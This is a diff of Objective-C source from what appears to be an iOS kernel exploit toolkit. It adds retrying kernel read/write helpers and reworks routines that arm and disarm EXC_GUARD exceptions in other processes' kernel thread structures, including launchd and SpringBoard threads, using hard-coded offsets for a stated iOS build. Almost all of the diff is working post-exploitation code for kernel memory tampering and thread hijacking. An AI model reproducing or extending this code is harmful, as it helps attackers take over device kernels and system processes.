@@ -8,9 +8,11 @@
 #import "Thread.h"
 
 #import <Foundation/Foundation.h>
+#import <unistd.h>
 #import "../kexploit/kutils.h"
 #import "../kexploit/krw.h"
 #import "../kexploit/ksafe.h"
+#import "../kexploit/offsets.h"
 #import "../kexploit/kexploit_opa334.h"
 
 // xnu-10002.81.5/osfmk/kern/ast.h
@@ -18,65 +20,185 @@
 
 // xnu-10002.81.5/osfmk/kern/thread.h
 #define TH_IN_MACH_EXCEPTION    0x8000          /* Thread is currently handling a mach exception */
+#define TH_OPTIONS_OFF          0xc8ULL         /* thread->options (u16; bit15 = TH_IN_MACH_EXCEPTION) */
 
 // xnu-11417.140.69/bsd/sys/reason.h
 #define OS_REASON_GUARD         23
+// xnu osfmk/mach/exception_types.h
+#define RC_EXC_GUARD_TYPE       12
+
+// iOS 27 24B5089g thread/CPU layout (lara-f2 docs/REMOTECALL.md §1):
+//   thread+0x1b8 -> machine.cpu; cpu+0x30 = active_thread; cpu+0x4c = pending_ast.
+#define RC_THREAD_CPU_OFF            0x1b8ULL
+#define RC_CPU_ACTIVE_THREAD_OFF     0x30ULL
+#define RC_CPU_PENDING_AST_OFF       0x4cULL
+
+// ---- iOS 27 checked primitives, local to TaskRop ----------------------------
+// A read is adopted only when two consecutive reads agree (up to 8 tries); a
+// write is read back and retried (up to 6 tries). Read-modify-write of a u32
+// always operates on the 8-byte aligned qword containing it (ast-4, task+off-4)
+// so the adjacent 4 bytes are preserved — the 32-byte block write was what
+// killed the Terminus read path on 27.2 (live 11:36:15).
+bool thread_read64_checked(uint64_t addr, uint64_t *out)
+{
+    if (!out) return false;
+    uint64_t prev = 0;
+    bool have = false;
+    for (int i = 0; i < 8; i++) {
+        uint64_t v = 0;
+        if (!early_kread_checked(addr, &v, sizeof(v))) return false;
+        if (have && v == prev) { *out = v; return true; }
+        prev = v; have = true;
+        usleep(2000);
+    }
+    if (have) *out = prev;
+    return false;
+}
+
+bool thread_write64_checked(uint64_t addr, uint64_t value)
+{
+    for (int i = 0; i < 6; i++) {
+        kwrite64(addr, value);
+        uint64_t back = 0;
+        if (thread_read64_checked(addr, &back) && back == value) return true;
+        usleep(2000);
+    }
+    return false;
+}
+
+bool thread_read_u32_checked(uint64_t addr, uint32_t *out)
+{
+    if (!out) return false;
+    uint64_t base = addr & ~7ULL;
+    uint64_t q = 0;
+    if (!thread_read64_checked(base, &q)) return false;
+    *out = (uint32_t)(q >> ((addr & 7ULL) * 8));
+    return true;
+}
+
+bool thread_write_u32_checked(uint64_t addr, uint32_t value)
+{
+    uint64_t base = addr & ~7ULL;
+    unsigned shift = (unsigned)((addr & 7ULL) * 8);
+    uint64_t mask = 0xffffffffULL << shift;
+    for (int i = 0; i < 6; i++) {
+        uint64_t q = 0;
+        if (thread_read64_checked(base, &q)) {
+            uint64_t nq = (q & ~mask) | ((uint64_t)value << shift);
+            if (nq == q) return true;
+            if (thread_write64_checked(base, nq)) return true;
+        }
+        usleep(2000);
+    }
+    return false;
+}
+
+// Clear TH_IN_MACH_EXCEPTION (thread+0xc8 bit15) before replying a state: the
+// exception-reply conversion takes the in-exception path when it is set.
+bool thread_clear_in_mach_exception(uint64_t thread)
+{
+    if (!is_kaddr_valid(thread)) return false;
+    uint64_t q = 0, q2 = 0;
+    if (!thread_read64_checked(thread + TH_OPTIONS_OFF, &q)) return false;
+    if (!(q & TH_IN_MACH_EXCEPTION)) return true;
+    if (!thread_write64_checked(thread + TH_OPTIONS_OFF, q & ~(uint64_t)TH_IN_MACH_EXCEPTION))
+        return false;
+    if (!thread_read64_checked(thread + TH_OPTIONS_OFF, &q2)) return false;
+    return !(q2 & TH_IN_MACH_EXCEPTION);
+}
 
 bool inject_guard_exception(uint64_t thread, uint64_t code)
 {
-    if (!is_kaddr_valid(thread_get_t_tro(thread)))
-    {
-        printf("[%s:%d] got invalid tro of thread, not injecting exception since thread is dead", __FUNCTION__, __LINE__);
+    if (!is_kaddr_valid(thread) || !is_kaddr_valid(thread_get_t_tro(thread))) {
+        printf("[%s:%d] got invalid tro of thread, not injecting exception since thread is dead\n", __FUNCTION__, __LINE__);
+        return false;
+    }
+    if (!off_thread_ast || !off_thread_mach_exc_info_os_reason ||
+        !off_thread_mach_exc_info_code) {
+        printf("[%s:%d] guard offsets missing (ast=%#x os_reason=%#x code=%#x) — "
+               "refusing to write\n", __FUNCTION__, __LINE__,
+               off_thread_ast, off_thread_mach_exc_info_os_reason,
+               off_thread_mach_exc_info_code);
         return false;
     }
 
-    // All-or-nothing (round 8): launchd threads churn, and a thread freed
-    // BETWEEN the caller's validation and these writes takes the writes into a
-    // freed threads-zone element (panic-full-2026-09-29-215904). Snapshot the
-    // pre-write state, write, then VERIFY every field — on any mismatch,
-    // restore the pre-write values and report failure loudly, so a partial
-    // arm can never persist.
-    if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
-        uint32_t oldReason = kread32(thread + off_thread_mach_exc_info_os_reason);
-        uint32_t oldType   = kread32(thread + off_thread_mach_exc_info_exception_type);
-        uint64_t oldCode   = kread64(thread + off_thread_mach_exc_info_code);
-        uint32_t oldAst    = kread32(thread + off_thread_ast);
+    // Snapshot the whole guard record first so a partial write can be rolled
+    // back (thread freed mid-arm, KRW dropped mid-write, ...).
+    uint64_t oldInfo = 0, oldCode = 0, oldSub = 0;
+    uint32_t oldAst = 0;
+    if (!thread_read64_checked(thread + off_thread_mach_exc_info_os_reason, &oldInfo) ||
+        !thread_read64_checked(thread + off_thread_mach_exc_info_code, &oldCode) ||
+        !thread_read64_checked(thread + off_thread_mach_exc_info_code + 8, &oldSub) ||
+        !thread_read_u32_checked(thread + off_thread_ast, &oldAst)) {
+        printf("[%s:%d] guard snapshot read failed on thread %#llx — NOT writing\n",
+               __FUNCTION__, __LINE__, thread);
+        return false;
+    }
 
-        kwrite32(thread + off_thread_mach_exc_info_os_reason, OS_REASON_GUARD);
-        kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
-        kwrite64(thread + off_thread_mach_exc_info_code, code);
-        kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
+    // os_reason = OS_REASON_GUARD (low 32), exception_type = EXC_GUARD (high 32):
+    // one 8-byte aligned write, value (12<<32)|23.
+    uint64_t osType = ((uint64_t)RC_EXC_GUARD_TYPE << 32) | (uint64_t)OS_REASON_GUARD;
+    uint32_t newAst = oldAst | AST_GUARD;
 
-        if (kread32(thread + off_thread_mach_exc_info_os_reason) != OS_REASON_GUARD ||
-            kread32(thread + off_thread_mach_exc_info_exception_type) != 0 ||
-            kread64(thread + off_thread_mach_exc_info_code) != code ||
-            !(kread32(thread + off_thread_ast) & AST_GUARD)) {
-            printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
-                   "failed (thread freed mid-arm?); pre-write state restored\n",
-                   __FUNCTION__, __LINE__, thread);
-            kwrite32(thread + off_thread_mach_exc_info_os_reason, oldReason);
-            kwrite32(thread + off_thread_mach_exc_info_exception_type, oldType);
-            kwrite64(thread + off_thread_mach_exc_info_code, oldCode);
-            kwrite32(thread + off_thread_ast, oldAst);
-            return false;
-        }
-    } else {
-        uint64_t oldCode = kread64(thread + off_thread_guard_exc_info_code);
-        uint32_t oldAst  = kread32(thread + off_thread_ast);
+    bool ok = thread_write64_checked(thread + off_thread_mach_exc_info_os_reason, osType)
+           && thread_write64_checked(thread + off_thread_mach_exc_info_code, code)
+           && thread_write64_checked(thread + off_thread_mach_exc_info_code + 8, 0)
+           && thread_write_u32_checked(thread + off_thread_ast, newAst);
 
-        kwrite64(thread + off_thread_guard_exc_info_code, code);
-        kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
-
-        if (kread64(thread + off_thread_guard_exc_info_code) != code ||
-            !(kread32(thread + off_thread_ast) & AST_GUARD)) {
-            printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
-                   "failed (thread freed mid-arm?); pre-write state restored\n",
-                   __FUNCTION__, __LINE__, thread);
-            kwrite64(thread + off_thread_guard_exc_info_code, oldCode);
-            kwrite32(thread + off_thread_ast, oldAst);
-            return false;
+    // If this thread is the CPU's current thread, raise its pending AST too so
+    // the exception is taken on return to user mode immediately instead of
+    // waiting for the thread's next natural AST point.
+    uint64_t cpu = 0, active = 0;
+    bool cpuTouched = false;
+    uint32_t oldCpuAst = 0;
+    if (ok && thread_read64_checked(thread + RC_THREAD_CPU_OFF, &cpu) &&
+        is_kaddr_valid(cpu) &&
+        thread_read64_checked(cpu + RC_CPU_ACTIVE_THREAD_OFF, &active) &&
+        active == thread) {
+        if (thread_read_u32_checked(cpu + RC_CPU_PENDING_AST_OFF, &oldCpuAst)) {
+            uint32_t newCpuAst = oldCpuAst | AST_GUARD;
+            if (newCpuAst != oldCpuAst) {
+                if (thread_write_u32_checked(cpu + RC_CPU_PENDING_AST_OFF, newCpuAst))
+                    cpuTouched = true;
+                else
+                    ok = false;
+            }
         }
     }
+
+    if (ok) {
+        uint64_t vInfo = 0, vCode = 0, vSub = 0;
+        uint32_t vAst = 0;
+        ok = thread_read64_checked(thread + off_thread_mach_exc_info_os_reason, &vInfo) &&
+             vInfo == osType &&
+             thread_read64_checked(thread + off_thread_mach_exc_info_code, &vCode) &&
+             vCode == code &&
+             thread_read64_checked(thread + off_thread_mach_exc_info_code + 8, &vSub) &&
+             vSub == 0 &&
+             thread_read_u32_checked(thread + off_thread_ast, &vAst) &&
+             (vAst & AST_GUARD);
+        if (ok && cpuTouched) {
+            uint32_t vCpu = 0;
+            ok = thread_read_u32_checked(cpu + RC_CPU_PENDING_AST_OFF, &vCpu) &&
+                 (vCpu & AST_GUARD);
+        }
+    }
+
+    if (!ok) {
+        printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — guard verify "
+               "failed (thread freed mid-arm / KRW lost?); pre-write state restored\n",
+               __FUNCTION__, __LINE__, thread);
+        (void)thread_write_u32_checked(thread + off_thread_ast, oldAst);
+        (void)thread_write64_checked(thread + off_thread_mach_exc_info_os_reason, oldInfo);
+        (void)thread_write64_checked(thread + off_thread_mach_exc_info_code, oldCode);
+        (void)thread_write64_checked(thread + off_thread_mach_exc_info_code + 8, oldSub);
+        if (cpuTouched)
+            (void)thread_write_u32_checked(cpu + RC_CPU_PENDING_AST_OFF, oldCpuAst);
+        return false;
+    }
+
+    printf("[RC] guard inject OK thread=%#llx ast=%#x cpu_ast=%d code=%#llx\n",
+           thread, newAst, cpuTouched ? 1 : 0, code);
     return true;
 }
 
@@ -88,9 +210,7 @@ bool clear_guard_exception(uint64_t thread)
     // faults the kernel synchronously — the copy_validate class) or REUSED by
     // another live thread (a kwrite then corrupts an object we do not own).
     // So: gate the reads, then gate the WRITE on the read-back proving this
-    // slot still carries OUR arm. A live thread we armed keeps AST_GUARD set
-    // until we clear it, so the ownership check never skips a real un-arm —
-    // the 195243-class orphaned-guard contract is preserved.
+    // slot still carries OUR arm.
     if (!is_kaddr_valid(thread)) {
         printf("[%s:%d] un-arm skipped: thread %#llx not a kernel pointer\n",
                __FUNCTION__, __LINE__, thread);
@@ -99,16 +219,12 @@ bool clear_guard_exception(uint64_t thread)
     uint32_t span = MAX(off_thread_ast + 4,
                     MAX(off_thread_mach_exc_info_code + 8,
                         off_thread_guard_exc_info_code + 8));
-    // The ksafe map is a snapshot taken when it was brought up (e.g. by the
-    // Process Viewer). A thread created after that -- like the SpringBoard
-    // threads armed for a later File Browser unlock -- reads as "not mapped"
-    // although it is live and armed; skipping its un-arm left the guard
-    // pending, and SpringBoard died of that EXC_GUARD (INVALID_RIGHT) seconds
-    // later (SpringBoard-2026-10-10-151450). A skipped un-arm of a live thread
-    // is a certain crash, so refresh the snapshot and re-check before
-    // skipping; only a thread still unmapped in a fresh snapshot is skipped.
+    // The ksafe map is a snapshot taken when it was brought up. A thread
+    // created after that reads as "not mapped" although it is live and armed;
+    // skipping its un-arm left the guard pending and SpringBoard died of that
+    // EXC_GUARD. Refresh the snapshot and re-check before skipping.
     if (ksafe_available() && !kaddr_is_mapped(thread, span)) {
-        (void)ksafe_refresh();   // rate-limited; a refresh just done counts too
+        (void)ksafe_refresh();
         if (!kaddr_is_mapped(thread, span)) {
             printf("[%s:%d] un-arm skipped: thread %#llx outside the ksafe map "
                    "even after a refresh — no deref\n",
@@ -120,34 +236,30 @@ bool clear_guard_exception(uint64_t thread)
                __FUNCTION__, __LINE__, thread);
     }
     krw_op_error_clear();   // sticky/process-wide — reflect only THIS read
-    uint32_t ast = kread32(thread + off_thread_ast);
-    if (krw_op_error()) {
-        // The read zero-filled: we cannot tell armed from reused. Writing on
-        // unverifiable state risks corrupting a reused slot (and the write
-        // would fail safe anyway while the sockets are down). Loud, because a
-        // LIVE armed thread we could not un-arm is the 195243-class
-        // detonator.
+    uint32_t ast = 0;
+    bool astRead = thread_read_u32_checked(thread + off_thread_ast, &ast);
+    if (!astRead || krw_op_error()) {
         printf("[%s:%d] UN-ARM UNVERIFIABLE on thread %#llx — ast read "
-               "zero-filled (KRW op-error); NOT writing. If the thread is live "
-               "and armed, its guard may orphan at teardown\n",
+               "zero-filled/failed (KRW op-error); NOT writing. If the thread is "
+               "live and armed, its guard may orphan at teardown\n",
                __FUNCTION__, __LINE__, thread);
         return false;
     }
     if (!(ast & AST_GUARD)) {
         // Not armed: already cleared, the trap was already consumed, or the
-        // slot was freed/reused — nothing of ours is there, and writing would
-        // touch an object we do not own. Common path for threads that already
-        // trapped.
+        // slot was freed/reused — nothing of ours is there.
         return true;
     }
 
-    kwrite32(thread + off_thread_ast, ast & ~AST_GUARD);
+    if (!thread_write_u32_checked(thread + off_thread_ast, ast & ~AST_GUARD)) {
+        printf("[%s:%d] UN-ARM WRITE FAILED on thread %#llx (ast=%#x)\n",
+               __FUNCTION__, __LINE__, thread, ast);
+        return false;
+    }
 
-    // Round 13: PROVE the un-arm landed. An orphaned AST_GUARD whose exc-info
-    // points at a torn-down session's port is the 195243-class detonator
-    // (exception to a dead port → launchd exits ~22 s later). The arm path
-    // readback-verifies; the un-arm now does too, loudly.
-    uint32_t astAfter = kread32(thread + off_thread_ast);
+    uint32_t astAfter = 0;
+    if (!thread_read_u32_checked(thread + off_thread_ast, &astAfter))
+        astAfter = ast;
     bool cleared = !(astAfter & AST_GUARD);
     if (!cleared) {
         printf("[%s:%d] UN-ARM VERIFY FAILED on thread %#llx (ast=%#x still has "
@@ -155,14 +267,31 @@ bool clear_guard_exception(uint64_t thread)
                __FUNCTION__, __LINE__, thread, astAfter);
     }
 
-    if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
-        if(kread32(thread + off_thread_mach_exc_info_os_reason) == OS_REASON_GUARD && kread32(thread + off_thread_mach_exc_info_exception_type) == 0) {
-            kwrite32(thread + off_thread_mach_exc_info_os_reason, 0);
-            kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
-            kwrite64(thread + off_thread_mach_exc_info_code, 0);
+    // Symmetric CPU pending AST: only if this thread is the CPU's active one.
+    {
+        uint64_t cpu = 0, active = 0;
+        uint32_t cpuAst = 0;
+        if (thread_read64_checked(thread + RC_THREAD_CPU_OFF, &cpu) &&
+            is_kaddr_valid(cpu) &&
+            thread_read64_checked(cpu + RC_CPU_ACTIVE_THREAD_OFF, &active) &&
+            active == thread &&
+            thread_read_u32_checked(cpu + RC_CPU_PENDING_AST_OFF, &cpuAst) &&
+            (cpuAst & AST_GUARD)) {
+            (void)thread_write_u32_checked(cpu + RC_CPU_PENDING_AST_OFF,
+                                           cpuAst & ~AST_GUARD);
+        }
+    }
+
+    if (SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
+        uint64_t info = 0;
+        if (thread_read64_checked(thread + off_thread_mach_exc_info_os_reason, &info) &&
+            (uint32_t)info == OS_REASON_GUARD) {
+            (void)thread_write64_checked(thread + off_thread_mach_exc_info_os_reason, 0);
+            (void)thread_write64_checked(thread + off_thread_mach_exc_info_code, 0);
+            (void)thread_write64_checked(thread + off_thread_mach_exc_info_code + 8, 0);
         }
     } else {
-        kwrite64(thread + off_thread_guard_exc_info_code, 0);
+        (void)thread_write64_checked(thread + off_thread_guard_exc_info_code, 0);
     }
     return cleared;
 }
